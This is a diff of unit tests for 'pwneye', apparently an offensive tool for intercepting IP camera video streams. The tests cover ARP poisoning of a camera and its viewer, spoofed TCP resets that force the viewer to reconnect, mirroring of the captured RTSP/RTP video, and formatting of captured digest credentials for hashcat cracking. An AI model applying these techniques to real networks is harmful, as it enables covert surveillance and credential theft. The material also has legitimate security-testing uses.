@@ -48,6 +48,19 @@ class InterceptionParserTests(unittest.TestCase):
         ):
             parse_intercept("-t", "192.0.2.5", "-i", "en0")
 
+    def test_force_reconnect_requires_intercept(self):
+        args = parse_intercept(
+            "-t", "192.0.2.5", "--intercept", "--viewer", "*", "--mirror",
+            "--force-reconnect",
+        )
+        self.assertTrue(args.force_reconnect)
+        with self.assertRaises(SystemExit), patch("sys.stdout", io.StringIO()), patch(
+            "sys.stderr", io.StringIO()
+        ):
+            parse_intercept(
+                "-t", "192.0.2.5", "--viewer", "*", "--mirror", "--force-reconnect"
+            )
+
     def test_capture_and_mirror_options(self):
         capture = parse_intercept(
             "-t", "192.0.2.5", "--intercept", "--viewer", "*", "--capture-creds"
@@ -172,6 +185,24 @@ class ArpTests(unittest.TestCase):
         )
         self.assertIsNone(arp._normalize_mac("00:00:00:00:00:00"))
 
+    def test_send_tcp_reset_builds_spoofed_rst(self):
+        with patch.object(arp, "sendp") as sendp:
+            self.assertTrue(arp.send_tcp_reset(
+                interface_name="en0",
+                src_mac="aa:aa:aa:aa:aa:aa",
+                dst_mac="cc:cc:cc:cc:cc:cc",
+                src_ip="192.0.2.5",
+                dst_ip="192.0.2.9",
+                src_port=554,
+                dst_port=50000,
+                seq=1234,
+            ))
+        sendp.assert_called_once()
+        packet = sendp.call_args.args[0]
+        self.assertEqual(packet[arp.IP].src, "192.0.2.5")
+        self.assertEqual(packet[arp.TCP].flags, "R")
+        self.assertEqual(packet[arp.TCP].seq, 1234)
+
     def test_spoofer_set_entries_restores_removed_entries(self):
         spoofer = arp.ArpSpoofer([self.interface])
         first = arp.ArpPoisonEntry(
@@ -198,6 +229,58 @@ class ArpTests(unittest.TestCase):
                 for packet in restored_packets
             )
         )
+        # Background restoration of unrelated hosts uses only our station
+        # Ethernet source (no forged-source frames that could confuse AP/switch
+        # MAC learning). Full restore also sends targeted legitimate-source
+        # frames for clients that validate Ethernet src == ARP sender MAC.
+        for packet in restored_packets:
+            if packet.haslayer(arp.ARP):
+                self.assertEqual(packet[arp.Ether].src, self.interface.mac)
+        with patch.object(arp, "sendp") as sendp:
+            spoofer._restore_entries([first], repeats=1)
+        sources = {
+            call.args[0][arp.Ether].src
+            for call in sendp.call_args_list
+        }
+        self.assertIn(self.interface.mac, sources)
+        self.assertIn("bb:bb:bb:bb:bb:bb", sources)
+
+
+    def test_arp_watcher_answers_requests_even_for_known_entries(self):
+        spoofer = arp.ArpSpoofer([self.interface])
+        first = arp.ArpPoisonEntry(
+            "en0", "192.0.2.9", "cc:cc:cc:cc:cc:cc",
+            "192.0.2.5", "bb:bb:bb:bb:bb:bb",
+        )
+        second = arp.ArpPoisonEntry(
+            "en0", "192.0.2.5", "bb:bb:bb:bb:bb:bb",
+            "192.0.2.9", "cc:cc:cc:cc:cc:cc",
+        )
+        spoofer.set_entries([first, second])
+        spoofer._watch_camera_ip = "192.0.2.5"
+        spoofer._watch_camera_mac = "bb:bb:bb:bb:bb:bb"
+        spoofer._watch_viewer_ip = "192.0.2.9"
+        spoofer._watch_viewer_mac = "cc:cc:cc:cc:cc:cc"
+        request = (
+            arp.Ether(src="cc:cc:cc:cc:cc:cc", dst="ff:ff:ff:ff:ff:ff")
+            / arp.ARP(
+                op=1,
+                hwsrc="cc:cc:cc:cc:cc:cc",
+                psrc="192.0.2.9",
+                hwdst="00:00:00:00:00:00",
+                pdst="192.0.2.5",
+            )
+        )
+        with patch.object(arp, "sendp") as sendp:
+            spoofer._handle_arp_packet(request)
+        self.assertGreaterEqual(sendp.call_count, 2)
+        poisons = [call.args[0] for call in sendp.call_args_list]
+        self.assertTrue(any(
+            packet[arp.ARP].psrc == "192.0.2.5"
+            and packet[arp.ARP].hwsrc == self.interface.mac
+            and packet[arp.Ether].dst == "cc:cc:cc:cc:cc:cc"
+            for packet in poisons
+        ))
 
 
 class RtspMitmTests(unittest.TestCase):
@@ -252,6 +335,62 @@ class RtspMitmTests(unittest.TestCase):
     def _tcp(src, dst, sport, dport, seq, payload):
         return IP(src=src, dst=dst) / TCP(sport=sport, dport=dport, seq=seq, flags="PA") / Raw(load=payload)
 
+    @staticmethod
+    def _rtp_h264(payload=b"video", *, timestamp=0, nal_type=5, marker=True):
+        rtp_header = (
+            bytes([0x80, 96 | (0x80 if marker else 0), 0, 1])
+            + int(timestamp).to_bytes(4, "big")
+            + b"\x00\x00\x00\x01"
+        )
+        return rtp_header + bytes([nal_type]) + payload
+
+    def test_force_disconnect_tracks_pure_ack_reverse_flow(self):
+        interceptor, _events = self._make_interceptor()
+        # Camera->viewer interleaved media starts midstream.
+        rtp = self._rtp_h264(b"video", timestamp=1, nal_type=5)
+        frame = b"$" + bytes([0]) + len(rtp).to_bytes(2, "big") + rtp
+        interceptor._on_packet(
+            self._tcp("192.0.2.5", "192.0.2.9", 554, 50000, 100, frame)
+        )
+        # Viewer->camera pure ACK carries no payload but tracks its TCP seq.
+        ack = IP(src="192.0.2.9", dst="192.0.2.5") / TCP(
+            sport=50000, dport=554, seq=9000, ack=100 + len(frame), flags="A"
+        )
+        interceptor._on_packet(ack)
+        resets = interceptor.force_disconnect("192.0.2.9")
+        by_src = {item["src_ip"]: item for item in resets}
+        self.assertIn("192.0.2.5", by_src)
+        self.assertIn("192.0.2.9", by_src)
+        self.assertEqual(by_src["192.0.2.5"]["seq"], 100 + len(frame))
+        self.assertEqual(by_src["192.0.2.9"]["seq"], 9000)
+
+    def test_new_syn_emits_connect_event_and_protects_reconnect(self):
+        interceptor, events = self._make_interceptor()
+        syn = IP(src="192.0.2.9", dst="192.0.2.5") / TCP(
+            sport=50123, dport=554, seq=700, flags="S"
+        )
+        interceptor._on_packet(syn)
+        captured = []
+        while not events.empty():
+            captured.append(events.get())
+        self.assertTrue(any(
+            event.get("type") == "connect"
+            and event.get("client_ip") == "192.0.2.9"
+            and event.get("camera_ip") == "192.0.2.5"
+            for event in captured
+        ))
+        self.assertTrue(interceptor.handshake_in_progress("192.0.2.9"))
+        self.assertEqual(interceptor.force_disconnect("192.0.2.9"), [])
+
+    def test_force_disconnect_does_not_clobber_active_handshake(self):
+        interceptor, _events = self._make_interceptor()
+        request = b"DESCRIBE rtsp://192.0.2.5:554/live RTSP/1.0\r\nCSeq: 1\r\n\r\n"
+        interceptor._on_packet(
+            self._tcp("192.0.2.9", "192.0.2.5", 50000, 554, 1, request)
+        )
+        self.assertEqual(interceptor.force_disconnect("192.0.2.9"), [])
+        self.assertIn(("192.0.2.9", "192.0.2.5", 50000), interceptor._sessions)
+
     def test_udp_session_mirrors_rtp_and_emits_stream_event(self):
         interceptor, events = self._make_interceptor()
         url = "rtsp://192.0.2.5:554/live"
@@ -286,7 +425,7 @@ class RtspMitmTests(unittest.TestCase):
         interceptor._on_packet(self._tcp(
             "192.0.2.5", "192.0.2.9", 554, 50000, 1 + len(response), setup_response,
         ))
-        rtp = bytes([0x80, 96, 0, 1, 0, 0, 0, 1, 0, 0, 0, 1]) + b"video"
+        rtp = self._rtp_h264(b"video", timestamp=0, nal_type=5)
         interceptor._on_packet(
             IP(src="192.0.2.5", dst="192.0.2.9") / UDP(sport=7000, dport=6000) / Raw(load=rtp)
         )
@@ -304,6 +443,30 @@ class RtspMitmTests(unittest.TestCase):
         self.assertIsNotNone(stream_event)
         self.assertEqual(stream_event["viewer_ip"], "192.0.2.9")
         self.assertIn(f"m=video {session.tracks[0].local_port}", Path(session.sdp_path).read_text())
+        self.assertFalse(session.mirror_active)
+        self.assertEqual(len(session.prebuffer), 1)
+
+        import socket
+        receiver = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        receiver.settimeout(0.1)
+        receiver.bind(("127.0.0.1", session.tracks[0].local_port))
+        rtp2 = self._rtp_h264(b"video2", timestamp=3000, nal_type=1)
+        interceptor._on_packet(
+            IP(src="192.0.2.5", dst="192.0.2.9") / UDP(sport=7000, dport=6000) / Raw(load=rtp2)
+        )
+        with self.assertRaises(socket.timeout):
+            receiver.recvfrom(2048)
+        self.assertEqual(len(session.prebuffer), 2)
+
+        self.assertTrue(interceptor.activate_mirror(session.key))
+        buffered = [receiver.recvfrom(2048)[0] for _ in range(2)]
+        self.assertEqual(buffered, [rtp, rtp2])
+        rtp3 = self._rtp_h264(b"video3", timestamp=6000, nal_type=1)
+        interceptor._on_packet(
+            IP(src="192.0.2.5", dst="192.0.2.9") / UDP(sport=7000, dport=6000) / Raw(load=rtp3)
+        )
+        self.assertEqual(receiver.recvfrom(2048)[0], rtp3)
+        receiver.close()
         interceptor.shutdown()
 
     def test_consumer_source_fans_out_to_additional_local_port(self):
@@ -365,6 +528,147 @@ class RtspMitmTests(unittest.TestCase):
         receiver.close()
         interceptor.shutdown()
         self.assertFalse(Path(aux_path).exists())
+
+    def test_external_peer_midstream_media_is_ignored(self):
+        events = queue.Queue()
+        interceptor = rtsp_mitm.RtspInterceptor(
+            interface_names=["en0"],
+            camera_ip="192.0.2.5",
+            viewer_ip=None,
+            local_subnet="192.0.2.0/24",
+            ignored_ips={"192.0.2.1", "192.0.2.10"},
+            events=events,
+        )
+        rtp = self._rtp_h264(b"cloud", timestamp=1, nal_type=5)
+        frame = b"$" + bytes([0]) + len(rtp).to_bytes(2, "big") + rtp
+        interceptor._on_packet(
+            self._tcp("192.0.2.5", "203.0.113.108", 554, 54000, 1, frame)
+        )
+        # Peer in the local subnet but matching the gateway/ignored IP is
+        # filtered as well.
+        interceptor._on_packet(
+            self._tcp("192.0.2.5", "192.0.2.1", 554, 54001, 1, frame)
+        )
+        captured = []
+        while not events.empty():
+            captured.append(events.get())
+        self.assertEqual(captured, [])
+
+    def test_activation_flushes_buffered_rtp_without_delay(self):
+        interceptor, events = self._make_interceptor()
+        url = "rtsp://192.0.2.5:554/live"
+        sdp = (
+            "v=0\r\no=- 0 0 IN IP4 192.0.2.5\r\ns=test\r\nt=0 0\r\n"
+            "c=IN IP4 192.0.2.5\r\nm=video 0 RTP/AVP 96\r\n"
+            "a=rtpmap:96 H264/90000\r\na=control:track1\r\n"
+        )
+        def tcp(src, dst, sport, dport, seq, payload):
+            interceptor._on_packet(self._tcp(src, dst, sport, dport, seq, payload))
+        req_seq = 1
+        resp_seq = 1
+        describe = f"DESCRIBE {url} RTSP/1.0\r\nCSeq: 1\r\n\r\n".encode()
+        tcp("192.0.2.9", "192.0.2.5", 50000, 554, req_seq, describe)
+        req_seq += len(describe)
+        body = sdp.encode()
+        response = (
+            f"RTSP/1.0 200 OK\r\nCSeq: 1\r\nContent-Length: {len(body)}\r\n\r\n"
+        ).encode() + body
+        tcp("192.0.2.5", "192.0.2.9", 554, 50000, resp_seq, response)
+        resp_seq += len(response)
+        setup = (
+            f"SETUP {url}/track1 RTSP/1.0\r\nCSeq: 2\r\n"
+            "Transport: RTP/AVP;unicast;client_port=6000-6001;server_port=7000-7001\r\n\r\n"
+        ).encode()
+        tcp("192.0.2.9", "192.0.2.5", 50000, 554, req_seq, setup)
+        req_seq += len(setup)
+        setup_response = (
+            "RTSP/1.0 200 OK\r\nCSeq: 2\r\n"
+            "Transport: RTP/AVP;unicast;client_port=6000-6001;"
+            "server_port=7000-7001;ssrc=1234\r\n\r\n"
+        ).encode()
+        tcp("192.0.2.5", "192.0.2.9", 554, 50000, resp_seq, setup_response)
+        resp_seq += len(setup_response)
+        import socket
+
+        def send_udp(payload):
+            interceptor._on_packet(
+                IP(src="192.0.2.5", dst="192.0.2.9")
+                / UDP(sport=7000, dport=6000)
+                / Raw(load=payload)
+            )
+
+        idr = self._rtp_h264(b"idr", timestamp=0, nal_type=5)
+        late = self._rtp_h264(b"p", timestamp=900000, nal_type=1)
+        send_udp(idr)
+        send_udp(late)
+        session = list(interceptor._sessions.values())[0]
+        receiver = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        receiver.settimeout(0.5)
+        receiver.bind(("127.0.0.1", session.tracks[0].local_port))
+        try:
+            self.assertTrue(interceptor.activate_mirror(session.key))
+            self.assertEqual(receiver.recvfrom(2048)[0], idr)
+            self.assertEqual(receiver.recvfrom(2048)[0], late)
+            live = self._rtp_h264(b"live", timestamp=900300, nal_type=1)
+            send_udp(live)
+            self.assertEqual(receiver.recvfrom(2048)[0], live)
+        finally:
+            receiver.close()
+            interceptor.shutdown()
+
+    def test_mirror_sink_exposes_only_active_video_track(self):
+        interceptor, _events = self._make_interceptor()
+        sdp = (
+            "v=0\r\no=- 0 0 IN IP4 192.0.2.5\r\ns=test\r\nt=0 0\r\n"
+            "c=IN IP4 192.0.2.5\r\nm=video 0 RTP/AVP 96\r\n"
+            "a=rtpmap:96 H264/90000\r\na=control:track1\r\n"
+            "m=video 0 RTP/AVP 98\r\n"
+            "a=rtpmap:98 H265/90000\r\na=control:track2\r\n"
+        )
+        session = rtsp_mitm.RtspSession(
+            key=("192.0.2.9", "192.0.2.5", 50000),
+            client_ip="192.0.2.9",
+            camera_ip="192.0.2.5",
+            client_port=50000,
+            sdp=sdp,
+            tracks=rtsp_mitm._parse_sdp_tracks(sdp),
+        )
+        path = interceptor._create_sink(session, "active", track_index=1)
+        try:
+            self.assertIsNotNone(path)
+            self.assertEqual(session.sinks[0].ports[0], 0)
+            self.assertGreater(session.sinks[0].ports[1], 0)
+            local = Path(path).read_text(encoding="utf-8")
+            self.assertEqual(local.count("m=video"), 1)
+            self.assertIn(f"m=video {session.sinks[0].ports[1]} RTP/AVP 98", local)
+            self.assertIn("H265/90000", local)
+            self.assertNotIn("H264/90000", local)
+        finally:
+            session.close_mirror()
+
+    def test_multi_track_sink_allocates_distinct_ports(self):
+        interceptor, _events = self._make_interceptor()
+        sdp = (
+            "v=0\r\no=- 0 0 IN IP4 192.0.2.5\r\ns=test\r\nt=0 0\r\n"
+            "c=IN IP4 192.0.2.5\r\nm=video 0 RTP/AVP 96\r\n"
+            "a=rtpmap:96 H264/90000\r\nm=audio 0 RTP/AVP 97\r\n"
+            "a=rtpmap:97 MPEG4-GENERIC/44100\r\n"
+        )
+        session = rtsp_mitm.RtspSession(
+            key=("192.0.2.9", "192.0.2.5", 50000),
+            client_ip="192.0.2.9",
+            camera_ip="192.0.2.5",
+            client_port=50000,
+            sdp=sdp,
+            tracks=rtsp_mitm._parse_sdp_tracks(sdp),
+        )
+        path = interceptor._create_sink(session, "multi")
+        try:
+            self.assertIsNotNone(path)
+            self.assertEqual(len(session.sinks[0].ports), 2)
+            self.assertEqual(len(set(session.sinks[0].ports)), 2)
+        finally:
+            session.close_mirror()
 
     def test_prepare_mirror_aux_sources_writes_sidecar(self):
         with tempfile.TemporaryDirectory() as directory:
@@ -529,6 +833,14 @@ class RtspMitmTests(unittest.TestCase):
         self.assertEqual(len(warnings), 1)
         self.assertIn("SDP", warnings[0])
         self.assertNotIn("restart playback", warnings[0])
+        resets = interceptor.force_disconnect("192.0.2.9")
+        self.assertEqual(len(resets), 1)
+        self.assertEqual(resets[0]["src_ip"], "192.0.2.5")
+        self.assertEqual(resets[0]["dst_ip"], "192.0.2.9")
+        self.assertEqual(resets[0]["src_port"], 554)
+        self.assertEqual(resets[0]["dst_port"], 50000)
+        self.assertEqual(resets[0]["seq"], 1 + len(frame))
+        self.assertEqual(interceptor.force_disconnect("192.0.2.9"), [])
         interceptor.shutdown()
 
     def test_interleaved_resync_skips_partial_frame_bytes(self):
@@ -603,6 +915,21 @@ class CapturedCredentialOutputTests(unittest.TestCase):
         self.assertEqual(len(lines), 1)
         self.assertIn(long_line, lines[0])
 
+    def test_interrupted_output_has_no_blank_gap(self):
+        from rich.console import Console
+        from pwneye.cli.tui import TUI
+
+        stream = io.StringIO()
+        tui = TUI(Console(file=stream, force_terminal=False, color_system=None, width=120))
+        tui.interrupted()
+        tui.warning("Restoring ARP tables and IPv4 forwarding...")
+        tui.info("ARP tables and IPv4 forwarding restored")
+        lines = [line for line in stream.getvalue().replace("\r", "").splitlines()]
+        self.assertEqual(len(lines), 3)
+        self.assertIn("CTRL-C detected. Aborting execution...", lines[0])
+        self.assertIn("Restoring ARP tables and IPv4 forwarding...", lines[1])
+        self.assertIn("ARP tables and IPv4 forwarding restored", lines[2])
+
     def test_hashcat_digest_line_formats_rtsp_and_qop_variants(self):
         from pwneye.core.utils.hashcat import build_hashcat_digest_line
 
@@ -666,10 +993,14 @@ class InterceptionEngineTests(unittest.TestCase):
         fake_spoofer.start = Mock()
         fake_spoofer.restore_all = Mock()
 
+        instances = []
+
         class FakeInterceptor:
             def __init__(self, *, events, **kwargs):
                 self.events = events
                 self.shutdown_called = False
+                self.activated = False
+                instances.append(self)
 
             def start(self):
                 self.events.put({
@@ -678,9 +1009,17 @@ class InterceptionEngineTests(unittest.TestCase):
                     "camera_port": 554,
                     "viewer_ip": "192.0.2.9",
                     "sdp_path": sdp_path,
+                    "session_key": ("192.0.2.9", "192.0.2.5", 50000),
                     "transport": "RTP/AVP;unicast;client_port=6000-6001;server_port=7000-7001",
                     "codec": "H264/90000",
                 })
+
+            def create_consumer_source(self, *args, **kwargs):
+                return None
+
+            def activate_mirror(self, session_key):
+                self.activated = True
+                return True
 
             def shutdown(self):
                 self.shutdown_called = True
@@ -696,6 +1035,7 @@ class InterceptionEngineTests(unittest.TestCase):
              patch.object(arp, "enable_ip_forwarding", return_value=forwarding), \
              patch.object(arp, "restore_ip_forwarding") as restore_forwarding, \
              patch.object(rtsp_mitm, "RtspInterceptor", FakeInterceptor), \
+             patch.object(engine, "_wait_for_viewer_ready", return_value=True), \
              patch.object(engine.viewer, "open_preview_managed", return_value=(process, None, None)) as open_managed:
             result = engine._run_rtsp_interception(args, tui)
 
@@ -706,9 +1046,97 @@ class InterceptionEngineTests(unittest.TestCase):
         self.assertEqual(attempt.url, sdp_path)
         fake_spoofer.restore_all.assert_called_once()
         restore_forwarding.assert_called_once_with(forwarding)
+        self.assertTrue(instances[0].activated)
         tui.start_live.assert_called()
         tui.stop_live.assert_called()
         tmp_dir.cleanup()
+
+    def test_force_reconnect_sends_tcp_reset_on_midstream_warning(self):
+        with patch(
+            "sys.argv",
+            [
+                "pwneye", "-t", "192.0.2.5", "--intercept", "--viewer", "192.0.2.9",
+                "--mirror", "--no-video", "--force-reconnect",
+            ],
+        ):
+            args = parse_args(Mock())
+        tui = Mock()
+        interface = arp.ArpInterface(
+            name="en0", ipv4="192.0.2.10", prefixlen=24,
+            mac="aa:aa:aa:aa:aa:aa", subnet=ipaddress.IPv4Network("192.0.2.0/24"),
+        )
+        fake_spoofer = Mock()
+        fake_spoofer.set_entries = Mock()
+        fake_spoofer.start = Mock()
+        fake_spoofer.start_watcher = Mock()
+        fake_spoofer.stop_watcher = Mock()
+        fake_spoofer.restore_all = Mock()
+        reset_mock = Mock(return_value=True)
+
+        class FakeInterceptor:
+            def __init__(self, *, events, **kwargs):
+                self.events = events
+                self.force_disconnect = Mock(return_value=[{
+                    "src_ip": "192.0.2.5",
+                    "dst_ip": "192.0.2.9",
+                    "src_port": 554,
+                    "dst_port": 50000,
+                    "seq": 1234,
+                }])
+
+            def start(self):
+                pending = [{
+                    "type": "warning",
+                    "message": "midstream session without SDP",
+                    "midstream": True,
+                    "client_ip": "192.0.2.9",
+                    "camera_ip": "192.0.2.5",
+                    "transport": "tcp",
+                }]
+
+                def get(*args, **kwargs):
+                    if pending:
+                        return pending.pop(0)
+                    raise KeyboardInterrupt
+
+                self.events.get = get
+
+            def shutdown(self):
+                pass
+
+        forwarding = arp.ForwardingState("linux", "0")
+        macs = {
+            "192.0.2.5": "bb:bb:bb:bb:bb:bb",
+            "192.0.2.9": "cc:cc:cc:cc:cc:cc",
+        }
+        with patch.object(arp, "check_privileges"), \
+             patch.object(arp, "resolve_ipv4", side_effect=lambda value: value), \
+             patch.object(arp, "resolve_interfaces", return_value=[interface]), \
+             patch.object(arp, "resolve_mac", side_effect=lambda iface, ip: macs[ip]), \
+             patch.object(arp, "ArpSpoofer", return_value=fake_spoofer), \
+             patch.object(arp, "enable_ip_forwarding", return_value=forwarding), \
+             patch.object(arp, "restore_ip_forwarding"), \
+             patch.object(arp, "send_tcp_reset", reset_mock), \
+             patch.object(rtsp_mitm, "RtspInterceptor", FakeInterceptor):
+            with self.assertRaises(KeyboardInterrupt):
+                engine._run_rtsp_interception(args, tui)
+
+        self.assertEqual(reset_mock.call_count, 2)
+        reset_mock.assert_any_call(
+            interface_name="en0",
+            src_mac="aa:aa:aa:aa:aa:aa",
+            dst_mac="cc:cc:cc:cc:cc:cc",
+            src_ip="192.0.2.5",
+            dst_ip="192.0.2.9",
+            src_port=554,
+            dst_port=50000,
+            seq=1234,
+        )
+        self.assertTrue(any(
+            "Forcing viewer" in str(call)
+            for call in tui.warning.call_args_list
+        ))
+        fake_spoofer.restore_all.assert_called_once()
 
     def test_all_viewer_narrows_arp_to_selected_host(self):
         with patch("sys.argv", ["pwneye", "-t", "192.0.2.5", "--intercept", "--viewer", "*", "--mirror"]):
@@ -762,7 +1190,10 @@ class InterceptionEngineTests(unittest.TestCase):
 
         self.assertEqual(result, ExitCode.SUCCESS)
         self.assertGreaterEqual(fake_spoofer.set_entries.call_count, 2)
-        fake_spoofer.stop_watcher.assert_called_once()
+        fake_spoofer.retarget_watcher.assert_called_with(
+            "192.0.2.9", "cc:cc:cc:cc:cc:cc"
+        )
+        fake_spoofer.stop_watcher.assert_not_called()
         fake_spoofer.restore_all.assert_called_once()
         tmp_dir.cleanup()
 
@@ -942,6 +1373,22 @@ class InterceptionEngineTests(unittest.TestCase):
 
         names = [call[0] for call in order.mock_calls]
         self.assertEqual(names, ["interrupted", "restore_all"])
+
+    def test_relay_command_forces_short_gop_for_mirrored_sdp(self):
+        from pwneye.core.viewer.client import _build_ffmpeg_relay_cmd
+
+        attempt = RtspAttempt("192.0.2.5", 554, "/", "", "", "udp", "/tmp/stream.sdp", "sdp")
+        cmd = _build_ffmpeg_relay_cmd(attempt, 5000, compatibility_mode=True)
+        self.assertIn("-force_key_frames", cmd)
+        self.assertIn("expr:gte(t,n_forced*1)", cmd)
+
+    def test_mirror_relay_does_not_map_unused_audio_track(self):
+        from pwneye.core.viewer.client import _build_ffmpeg_relay_cmd
+
+        attempt = RtspAttempt("192.0.2.5", 554, "/", "", "", "udp", "/tmp/stream.sdp", "sdp")
+        cmd = _build_ffmpeg_relay_cmd(attempt, 5000, compatibility_mode=True)
+        self.assertIn("0:v:0", cmd)
+        self.assertNotIn("0:a:0?", cmd)
 
     def test_sdp_command_builders_use_local_protocol(self):
         attempt = RtspAttempt("192.0.2.5", 554, "/", "", "", "udp", "/tmp/stream.sdp", "sdp")
